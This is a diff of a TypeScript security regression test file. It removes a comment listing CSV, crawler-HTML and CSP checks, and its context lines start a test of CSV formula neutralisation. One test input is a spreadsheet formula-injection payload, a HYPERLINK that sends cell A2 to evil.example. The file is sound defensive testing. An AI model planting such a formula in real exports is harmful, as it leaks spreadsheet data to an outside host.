@@ -5,12 +5,6 @@ import { resolve } from 'node:path';
 import { neutralizeSpreadsheetFormula, toCsv, toCsvCell } from '@/utils/csv';
 import { BOT_HTML_SECURITY_HEADERS } from '../../../functions/seo-shared';
 
-/**
- * Cycle H (traditional cybersecurity) web regressions.
- * - CYCLE-H-H15-01: CSV exports never hand a spreadsheet a formula.
- * - CYCLE-H-H14-01: crawler HTML from the Pages middleware is script-free.
- * - CYCLE-H-H14-02: the production CSP names no loopback API.
- */
 describe('CYCLE-H-H15-01 CSV formula neutralisation', () => {
   it.each([
     '=HYPERLINK("https://evil.example/?"&A2,"Open")',
